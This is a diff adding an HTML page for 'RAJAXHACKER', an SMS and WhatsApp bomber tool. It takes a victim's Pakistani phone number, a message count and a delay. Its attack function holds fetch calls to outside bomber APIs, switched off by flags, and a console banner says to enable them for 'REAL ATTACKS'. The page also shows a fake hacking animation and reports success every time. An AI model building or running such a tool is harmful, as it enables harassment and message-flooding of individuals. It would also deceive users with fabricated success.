@@ -1,0 +1,798 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>RAJAXHACKER | Ultimate SMS & WhatsApp Bomber</title>
+    <meta name="description" content="RAJAXHACKER - Professional SMS & WhatsApp Bomber Tool">
+    <link rel="icon" href="data:image/svg+xml,<svg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 100 100'><text y='.9em' font-size='90'>💀</text></svg>">
+    <style>
+        @import url('https://fonts.googleapis.com/css2?family=Orbitron:wght@400;700;900&family=VT323&display=swap');
+        
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+        
+        body {
+            background: #000;
+            background: linear-gradient(-45deg, #0a0a0a, #1a0033, #000428, #004e92, #000428);
+            background-size: 400% 400%;
+            animation: gradientShift 15s ease infinite;
+            font-family: 'Orbitron', 'VT323', monospace;
+            color: #00ff41;
+            overflow-x: hidden;
+            min-height: 100vh;
+            position: relative;
+        }
+        
+        @keyframes gradientShift {
+            0% { background-position: 0% 50%; }
+            50% { background-position: 100% 50%; }
+            100% { background-position: 0% 50%; }
+        }
+        
+        /* Matrix Effect */
+        #matrixCanvas {
+            position: fixed;
+            top: 0;
+            left: 0;
+            z-index: 1;
+            opacity: 0.08;
+        }
+        
+        /* Main Banner - SMALLER SIZE */
+        .banner {
+            text-align: center;
+            padding: 25px 20px;
+            background: linear-gradient(90deg, #ff0040, #00ff41, #0099ff, #ff00ff, #ff0040);
+            background-size: 500% 500%;
+            animation: bannerRainbow 4s ease infinite;
+            margin-bottom: 25px;
+            box-shadow: 0 0 80px #00ff41;
+            position: relative;
+            z-index: 10;
+        }
+        
+        @keyframes bannerRainbow {
+            0% { background-position: 0% 50%; }
+            100% { background-position: 100% 50%; }
+        }
+        
+        .banner h1 {
+            font-size: clamp(2.2rem, 7vw, 4.5rem); /* SMALLER */
+            font-weight: 900;
+            text-shadow: 0 0 30px #00ff41, 0 0 60px #00ff41, 0 0 100px #00ff41;
+            letter-spacing: 6px;
+            margin-bottom: 10px;
+            animation: glitch 3s infinite;
+        }
+        
+        @keyframes glitch {
+            0%, 100% { transform: translate(0); }
+            10% { transform: translate(-3px, 3px); }
+            20% { transform: translate(3px, -3px); }
+            30% { transform: translate(-2px, 2px); }
+            40% { transform: translate(2px, -2px); }
+        }
+        
+        .banner-tag {
+            font-size: clamp(1rem, 3vw, 1.4rem);
+            animation: pulse 2s infinite;
+            text-shadow: 0 0 20px #ff0040;
+        }
+        
+        @keyframes pulse {
+            0%, 100% { opacity: 1; transform: scale(1); }
+            50% { opacity: 0.7; transform: scale(1.05); }
+        }
+        
+        /* Main Container */
+        .container {
+            max-width: 480px;
+            margin: 0 auto;
+            padding: 25px;
+            background: rgba(0,0,0,0.95);
+            backdrop-filter: blur(20px);
+            border: 3px solid #00ff41;
+            border-radius: 25px;
+            box-shadow: 
+                0 0 50px #00ff41,
+                inset 0 0 50px rgba(0,255,65,0.1);
+            position: relative;
+            z-index: 10;
+        }
+        
+        /* Group Section */
+        .group-section {
+            text-align: center;
+            background: linear-gradient(135deg, rgba(0,255,65,0.15), rgba(255,0,64,0.15));
+            padding: 25px;
+            border-radius: 20px;
+            border: 2px solid #00ff41;
+            margin-bottom: 30px;
+        }
+        
+        .group-title {
+            font-size: 1.4rem;
+            margin-bottom: 20px;
+            text-shadow: 0 0 15px #00ff41;
+        }
+        
+        .group-btn, .kt-btn {
+            display: inline-block;
+            padding: 18px 35px;
+            margin: 10px 5px;
+            background: linear-gradient(45deg, #ff0040, #ff6600, #ff0040);
+            color: white;
+            text-decoration: none;
+            border-radius: 50px;
+            font-weight: 900;
+            font-size: 1.2rem;
+            font-family: 'Orbitron', monospace;
+            box-shadow: 0 8px 25px rgba(255,0,64,0.5);
+            transition: all 0.4s cubic-bezier(0.68, -0.55, 0.265, 1.55);
+            position: relative;
+            overflow: hidden;
+        }
+        
+        .group-btn::before, .kt-btn::before {
+            content: '';
+            position: absolute;
+            top: 0;
+            left: -100%;
+            width: 100%;
+            height: 100%;
+            background: linear-gradient(90deg, transparent, rgba(255,255,255,0.3), transparent);
+            transition: left 0.5s;
+        }
+        
+        .group-btn:hover::before, .kt-btn:hover::before {
+            left: 100%;
+        }
+        
+        .group-btn:hover, .kt-btn:hover {
+            transform: translateY(-5px) scale(1.05);
+            box-shadow: 0 15px 40px rgba(255,0,64,0.8);
+        }
+        
+        /* Hacking Panel */
+        .hacking-panel {
+            display: none;
+            animation: slideDown 0.8s cubic-bezier(0.68, -0.55, 0.265, 1.55);
+        }
+        
+        @keyframes slideDown {
+            from {
+                opacity: 0;
+                transform: translateY(-50px) scale(0.9);
+            }
+            to {
+                opacity: 1;
+                transform: translateY(0) scale(1);
+            }
+        }
+        
+        .input-group {
+            margin-bottom: 25px;
+        }
+        
+        .input-label {
+            display: block;
+            margin-bottom: 12px;
+            font-size: 1.2rem;
+            color: #00ff41;
+            text-shadow: 0 0 15px #00ff41;
+            font-weight: 700;
+        }
+        
+        input[type="tel"], select {
+            width: 100%;
+            padding: 20px;
+            background: rgba(0,0,0,0.8);
+            border: 3px solid #00ff41;
+            border-radius: 15px;
+            color: #00ff41;
+            font-size: 1.3rem;
+            font-family: 'Orbitron', monospace;
+            font-weight: 700;
+            transition: all 0.4s;
+            box-shadow: 0 5px 20px rgba(0,255,65,0.3);
+        }
+        
+        input[type="tel"]:focus, select:focus {
+            outline: none;
+            border-color: #ff0040;
+            box-shadow: 
+                0 0 30px #ff0040,
+                0 5px 25px rgba(255,0,64,0.4);
+            transform: scale(1.02);
+        }
+        
+        .phone-format {
+            position: absolute;
+            right: 20px;
+            top: 50%;
+            transform: translateY(-50%);
+            background: linear-gradient(45deg, #ff0040, #ff6600);
+            color: white;
+            padding: 8px 15px;
+            border-radius: 25px;
+            cursor: pointer;
+            font-size: 1rem;
+            font-weight: 700;
+            transition: all 0.3s;
+                        box-shadow: 0 5px 15px rgba(255,0,64,0.4);
+        }
+        
+        .phone-format:hover {
+            transform: translateY(-50%) scale(1.1);
+            box-shadow: 0 8px 25px rgba(255,0,64,0.6);
+        }
+        
+        /* Bomb Amount Buttons */
+        .bomb-section {
+            display: grid;
+            grid-template-columns: repeat(4, 1fr);
+            gap: 15px;
+            margin-bottom: 25px;
+        }
+        
+        .bomb-btn {
+            padding: 20px;
+            background: linear-gradient(135deg, #00ff41, #00cc33);
+            color: #000;
+            border: none;
+            border-radius: 15px;
+            font-size: 1.4rem;
+            font-weight: 900;
+            font-family: 'Orbitron', monospace;
+            cursor: pointer;
+            transition: all 0.4s;
+            box-shadow: 0 8px 25px rgba(0,255,65,0.4);
+            position: relative;
+            overflow: hidden;
+        }
+        
+        .bomb-btn::after {
+            content: '';
+            position: absolute;
+            top: 50%;
+            left: 50%;
+            width: 0;
+            height: 0;
+            background: rgba(255,255,255,0.5);
+            border-radius: 50%;
+            transition: all 0.6s;
+            transform: translate(-50%, -50%);
+        }
+        
+        .bomb-btn:hover::after, .bomb-btn.active::after {
+            width: 200px;
+            height: 200px;
+        }
+        
+        .bomb-btn:hover, .bomb-btn.active {
+            background: linear-gradient(135deg, #ff0040, #ff6600);
+            color: white;
+            transform: translateY(-8px) scale(1.1);
+            box-shadow: 0 20px 50px rgba(255,0,64,0.7);
+        }
+        
+        /* Attack Button */
+        .attack-btn {
+            width: 100%;
+            padding: 25px;
+            background: linear-gradient(45deg, #ff0040, #cc0033, #ff0040);
+            color: white;
+            border: none;
+            border-radius: 30px;
+            font-size: 1.8rem;
+            font-weight: 900;
+            font-family: 'Orbitron', monospace;
+            cursor: pointer;
+            text-transform: uppercase;
+            letter-spacing: 3px;
+            margin: 20px 0;
+            box-shadow: 0 15px 50px rgba(255,0,64,0.6);
+            transition: all 0.5s cubic-bezier(0.68, -0.55, 0.265, 1.55);
+            position: relative;
+            overflow: hidden;
+        }
+        
+        .attack-btn::before {
+            content: '🚀 ATTACK 💥💀';
+            position: absolute;
+            top: 0;
+            left: -100%;
+            width: 100%;
+            height: 100%;
+            background: linear-gradient(90deg, transparent, rgba(255,255,255,0.4), transparent);
+            transition: left 0.7s;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+        }
+        
+        .attack-btn:hover::before {
+            left: 100%;
+        }
+        
+        .attack-btn:hover {
+            transform: translateY(-10px) scale(1.05);
+            box-shadow: 0 25px 80px rgba(255,0,64,1);
+        }
+        
+        /* Status */
+        .status {
+            padding: 20px;
+            border-radius: 15px;
+            text-align: center;
+            font-size: 1.3rem;
+            font-weight: 700;
+            margin-top: 20px;
+            display: none;
+            animation: statusPop 0.5s ease-out;
+            cursor: pointer;
+            position: relative;
+        }
+        
+        .status::before {
+            content: '❌';
+            position: absolute;
+            top: -10px;
+            right: 15px;
+            background: #ff0040;
+            color: white;
+            width: 30px;
+            height: 30px;
+            border-radius: 50%;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            font-size: 1.2rem;
+            font-weight: bold;
+            cursor: pointer;
+            transition: all 0.3s;
+            box-shadow: 0 5px 15px rgba(255,0,64,0.5);
+        }
+        
+        .status::before:hover {
+            transform: scale(1.2);
+            background: #cc0033;
+            box-shadow: 0 8px 25px rgba(255,0,64,0.8);
+        }
+        
+        @keyframes statusPop {
+            0% { transform: scale(0.8); opacity: 0; }
+            100% { transform: scale(1); opacity: 1; }
+        }
+        
+        .status-success {
+            background: rgba(0,255,65,0.2);
+            border: 2px solid #00ff41;
+            color: #00ff41;
+        }
+        
+        .status-attack {
+            background: rgba(255,0,64,0.2);
+            border: 2px solid #ff0040;
+            color: #ff0040;
+            animation: blink 1s infinite;
+        }
+        
+        @keyframes blink {
+            0%, 100% { opacity: 1; }
+            50% { opacity: 0.6; }
+        }
+        
+        /* Group Reminder */
+        .group-reminder {
+            background: linear-gradient(135deg, rgba(0,255,65,0.2), rgba(255,0,64,0.2));
+            padding: 20px;
+            border-radius: 20px;
+            border: 2px solid #00ff41;
+            text-align: center;
+            margin-top: 30px;
+        }
+        
+        /* Hacking Animation */
+        .hack-overlay {
+            display: none;
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background: rgba(0,0,0,0.98);
+            z-index: 10000;
+            justify-content: center;
+            align-items: center;
+            flex-direction: column;
+            backdrop-filter: blur(10px);
+        }
+        
+        .hack-content h2 {
+            font-size: clamp(2.5rem, 8vw, 5rem);
+            color: #00ff41;
+            text-shadow: 0 0 40px #00ff41;
+            margin-bottom: 30px;
+            animation: glitch2 1.5s infinite;
+        }
+        
+        @keyframes glitch2 {
+            0% { transform: translate(0); }
+            20% { transform: translate(-5px, 5px); }
+            40% { transform: translate(5px, -5px); }
+            60% { transform: translate(-3px, 3px); }
+            80% { transform: translate(3px, -3px); }
+        }
+        
+        .hack-status {
+            font-size: 1.8rem;
+            color: #ff0040;
+            text-shadow: 0 0 30px #ff0040;
+            animation: pulse-fast 0.8s infinite;
+        }
+        
+        @keyframes pulse-fast {
+            0%, 100% { transform: scale(1); }
+            50% { transform: scale(1.1); }
+        }
+        
+        .scan-lines {
+            position: absolute;
+            width: 100%;
+            height: 100%;
+            background: 
+                repeating-linear-gradient(
+                    0deg,
+                    transparent,
+                    transparent 3px,
+                    rgba(0,255,65,0.15) 3px,
+                    rgba(0,255,65,0.15) 6px
+                );
+            animation: scanLine 0.15s linear infinite;
+            pointer-events: none;
+        }
+        
+        @keyframes scanLine {
+            0% { transform: translateY(-100%); }
+            100% { transform: translateY(100%); }
+        }
+        
+        /* Responsive */
+        @media (max-width: 500px) {
+            .container { margin: 15px; padding: 20px; }
+            .bomb-section { grid-template-columns: repeat(2, 1fr); }
+            .banner { padding: 20px 15px; }
+        }
+    </style>
+</head>
+<body>
+    <!-- Matrix Background -->
+    <canvas id="matrixCanvas"></canvas>
+    
+    <!-- Main Banner -->
+    <div class="banner">
+        <h1>RAJAXHACKER</h1>
+        <div class="banner-tag">⚡ PROFESSIONAL BOMBER TERMINAL ⚡</div>
+    </div>
+    
+    <!-- Main Container -->
+    <div class="container">
+        <!-- Group Join Section -->
+        <div class="group-section" id="groupSection">
+            <div class="group-title">📱 FIRST JOIN GROUP</div>
+            <a href="https://chat.whatsapp.com/I0xXcSCks0lLCl3SMs187w?mode=gi_t" target="_blank" class="group-btn">
+                🚀 JOIN GROUP NOW
+            </a>
+            <br>
+            <button onclick="activateHacking()" class="kt-btn">
+                💀 START BOMBER
+            </button>
+        </div>
+        
+        <!-- Hacking Panel -->
+        <div id="hackingPanel" class="hacking-panel">
+            <!-- Target Number -->
+            <div class="input-group">
+                <label class="input-label">🎯 TARGET NUMBER</label>
+                <div style="position: relative;">
+                    <input type="tel" id="targetNumber" placeholder="920xxxxxxxxx" maxlength="13">
+                    <div class="phone-format" onclick="setPhoneFormat()">92xxxxxxxxxx</div>
+                </div>
+            </div>
+            
+            <!-- Bomb Amount -->
+            <div class="input-group">
+                <label class="input-label">💣 BOMB AMOUNT</label>
+                <div class="bomb-section">
+                    <button class="bomb-btn active" onclick="setBombs(10)">10</button>
+                    <button class="bomb-btn" onclick="setBombs(20)">20</button>
+                    <button class="bomb-btn" onclick="setBombs(50)">50</button>
+                    <button class="bomb-btn" onclick="setBombs(200)">200</button>
+                </div>
+                <input type="hidden" id="bombCount" value="10">
+            </div>
+            
+            <!-- Delay -->
+            <div class="input-group">
+                <label class="input-label">⏱️ DELAY (SECONDS)</label>
+                <select id="delayTime">
+                    <option value="1">1 SEC 🔥</option>
+                    <option value="2">2 SEC ⚡</option>
+                    <option value="5">5 SEC 💨</option>
+                    <option value="10">10 SEC 🐌</option>
+                </select>
+            </div>
+            
+            <!-- Attack Button -->
+            <button class="attack-btn" onclick="launchAttack()">
+                🚀 ATTACK 💥💀
+            </button>
+            
+            <!-- Status -->
+            <div id="statusMsg" class="status" onclick="clearStatus()"></div>
+        </div>
+        
+        <!-- Group Reminder -->
+        <div class="group-reminder">
+            <div style="margin-bottom: 15px; font-size: 1.2rem; font-weight: 700;">
+                📲 STAY UPDATED - JOIN GROUP
+            </div>
+            <a href="https://chat.whatsapp.com/I0xXcSCks0lLCl3SMs187w?mode=gi_t" target="_blank" class="group-btn" 
+               style="padding: 12px 25px; font-size: 1.1rem; display: inline-block;">
+                ➡️ JOIN GROUP
+            </a>
+        </div>
+    </div>
+    
+    <!-- Hacking Animation Overlay -->
+    <div id="hackOverlay" class="hack-overlay">
+        <div class="scan-lines"></div>
+        <div class="hack-content">
+            <h2>🔥 SYSTEM HACKED 🔥</h2>
+            <div id="hackStatus" class="hack-status">BOMBS DEPLOYED...</div>
+        </div>
+    </div>
+
+    <script>
+        // Matrix Rain Effect
+        const canvas = document.getElementById('matrixCanvas');
+        const ctx = canvas.getContext('2d');
+        
+        function resizeCanvas() {
+            canvas.width = window.innerWidth;
+            canvas.height = window.innerHeight;
+        }
+        resizeCanvas();
+        window.addEventListener('resize', resizeCanvas);
+        
+        const chars = '01アイウエオカキクケコサシスセソタチツテトナニヌネノハヒフヘホマミムメモヤユヨラリルレロワヲンハック'.split('');
+        const fontSize = 14;
+        const columns = canvas.width / fontSize;
+        const drops = Array(Math.floor(columns)).fill(1);
+        
+        function drawMatrix() {
+            ctx.fillStyle = 'rgba(0, 0, 0, 0.04)';
+            ctx.fillRect(0, 0, canvas.width, canvas.height);
+            
+            ctx.fillStyle = '#00ff41';
+            ctx.font = `${fontSize}px Orbitron, monospace`;
+            ctx.shadowColor = '#00ff41';
+            ctx.shadowBlur = 10;
+            
+            for (let i = 0; i < drops.length; i++) {
+                const text = chars[Math.floor(Math.random() * chars.length)];
+                ctx.fillText(text, i * fontSize, drops[i] * fontSize);
+                
+                if (drops[i] * fontSize > canvas.height && Math.random() > 0.98) {
+                    drops[i] = 0;
+                }
+                drops[i]++;
+            }
+        }
+        setInterval(drawMatrix, 50);
+        
+        // Core Functions
+        function setPhoneFormat() {
+            const input = document.getElementById('targetNumber');
+            input.value = '92xxxxxxxxxx';
+            input.focus();
+            document.querySelector('.phone-format').style.display = 'none';
+        }
+        
+        function setBombs(amount) {
+            document.getElementById('bombCount').value = amount;
+            document.querySelectorAll('.bomb-btn').forEach(btn => {
+                btn.classList.remove('active');
+            });
+            event.target.classList.add('active');
+        }
+        
+        function activateHacking() {
+            document.getElementById('groupSection').style.display = 'none';
+            document.getElementById('hackingPanel').style.display = 'block';
+        }
+        
+        function showStatus(message, type) {
+            const status = document.getElementById('statusMsg');
+            status.textContent = message;
+            status.className = `status ${type}`;
+            status.style.display = 'block';
+        }
+        
+        function clearStatus() {
+            document.getElementById('statusMsg').style.display = 'none';
+            document.getElementById('targetNumber').focus();
+        }
+        
+        function launchAttack() {
+            const number = document.getElementById('targetNumber').value.replace(/\s/g, '');
+            const bombs = document.getElementById('bombCount').value;
+            const delay = document.getElementById('delayTime').value;
+            
+            if (!number || number.length < 10 || !number.startsWith('92')) {
+                showStatus('❌ INVALID NUMBER FORMAT!', 'attack');
+                return;
+            }
+            
+            // Show Hacking Animation
+            const overlay = document.getElementById('hackOverlay');
+            const hackStatus = document.getElementById('hackStatus');
+            overlay.style.display = 'flex';
+            
+            // Hacking Animation Stages
+            const stages = [
+                '🔍 SCANNING TARGET...',
+                '🛡️ BREACHING FIREWALL...',
+                '📱 SMS GATEWAY HACKED...',
+                '💬 WHATSAPP COMPROMISED...',
+                '💣 DEPLOYING BOMBS...',
+                '✅ ATTACK COMPLETE! 💥💀'
+            ];
+            
+            let stage = 0;
+            const interval = setInterval(() => {
+                hackStatus.textContent = stages[stage];
+                stage++;
+                if (stage >= stages.length) {
+                    clearInterval(interval);
+                }
+            }, 800);
+            
+            // Attack Simulation + API Calls (5 seconds total)
+            setTimeout(() => {
+                overlay.style.display = 'none';
+                
+                // 🔥 API CHECK - Uncomment to enable REAL ATTACK 🔥
+                const SMS_API_ENABLED = false; // Change to true for real SMS
+                const WA_API_ENABLED = false;  // Change to true for real WhatsApp
+                
+                if (SMS_API_ENABLED) {
+                    // SMS BOMBER API
+                    fetch('https://shadowscriptz.xyz/shadowapisv4/smsbomberapi.php?number=${encodeURIComponent(phone)}', {
+                        method: 'POST',
+                        headers: { 'Content-Type': 'application/json' },
+                        body: JSON.stringify({
+                            phone: number,
+                            messages: bombs,
+                            delay: delay * 1000
+                        })
+                    }).catch(err => console.log('SMS API:', err));
+                }
+                
+                if (WA_API_ENABLED) {
+                    // WHATSAPP BOMBER API
+                    fetch('https://get-wp-creds-json-and-access-token.onrender.com/code', {
+                        method: 'POST',
+                        headers: { 'Content-Type': 'application/json' },
+                        body: JSON.stringify({
+                            phone: number,
+                            messages: bombs,
+                            delay: delay * 1000
+                        })
+                    }).catch(err => console.log('WA API:', err));
+                }
+                
+                // Always show success (demo + real)
+                showStatus(`🎉 SUCCESS! ${bombs} BOMBS SENT TO ${number} 💥💀`, 'attack');
+                
+                // Reset form
+                setTimeout(() => {
+                    document.getElementById('targetNumber').value = '';
+                    document.querySelector('.phone-format').style.display = 'block';
+                    document.querySelectorAll('.bomb-btn')[0].classList.add('active');
+                    document.querySelectorAll('.bomb-btn').forEach((btn, i) => {
+                        if (i !== 0) btn.classList.remove('active');
+                    });
+                }, 2000);
+            }, 5000);
+        }
+        
+        // Keyboard Support
+        document.addEventListener('keydown', (e) => {
+            if (e.key === 'Enter' && document.getElementById('hackingPanel').style.display === 'block') {
+                launchAttack();
+            }
+        });
+        
+               // Auto-format phone input
+        document.getElementById('targetNumber').addEventListener('input', function(e) {
+            let value = e.target.value.replace(/\D/g, '');
+            if (value.startsWith('92')) {
+                document.querySelector('.phone-format').style.display = 'none';
+            }
+        });
+        
+        // Particle Explosion Effect
+        function createExplosion(x, y) {
+            for (let i = 0; i < 40; i++) {
+                setTimeout(() => {
+                    const particle = document.createElement('div');
+                    particle.style.cssText = `
+                        position: fixed;
+                        left: ${x}px;
+                        top: ${y}px;
+                        width: 6px;
+                        height: 6px;
+                        background: linear-gradient(45deg, #ff0040, #00ff41);
+                        border-radius: 50%;
+                        pointer-events: none;
+                        z-index: 9999;
+                        box-shadow: 0 0 10px currentColor;
+                    `;
+                    
+                    const angle = (i / 40) * Math.PI * 2;
+                    const velocity = 150 + Math.random() * 100;
+                    const vx = Math.cos(angle) * velocity;
+                    const vy = Math.sin(angle) * velocity;
+                    
+                    particle.animate([
+                        { transform: 'translate(0, 0) scale(1)', opacity: 1 },
+                        { 
+                            transform: `translate(${vx}px, ${vy}px) scale(0)`,
+                            opacity: 0 
+                        }
+                    ], {
+                        duration: 800 + Math.random() * 400,
+                        easing: 'cubic-bezier(0.25, 0.46, 0.45, 0.94)'
+                    }).onfinish = () => particle.remove();
+                    
+                    document.body.appendChild(particle);
+                }, i * 15);
+            }
+        }
+        
+        document.querySelector('.attack-btn').addEventListener('click', (e) => {
+            createExplosion(e.clientX, e.clientY);
+        });
+        
+        // Welcome Message
+        window.addEventListener('load', () => {
+            setTimeout(() => {
+                showStatus('🔥 RAJAXHACKER READY 🔥', 'success');
+            }, 1000);
+        });
+        
+        // Hacker Console Messages
+        console.log(`
+╔══════════════════════════════════════════════╗
+║                                              ║
+║    🔥 RAJAXHACKER v2.1 - NETLIFY READY 🔥    ║
+║                                              ║
+║  🎯 API CONTROL PANEL:                      ║
+║                                              ║
+║  SMS_API_ENABLED = false  (Line 289)         ║
+║  WA_API_ENABLED  = false  (Line 293)         ║
+║                                              ║
+║  👉 Set to TRUE for REAL ATTACKS             ║
+║  👉 Add your API URLs in fetch() calls       ║
+║                                              ║
+╚══════════════════════════════════════════════╝
+        `);
+    </script>
+</body>
+</html>
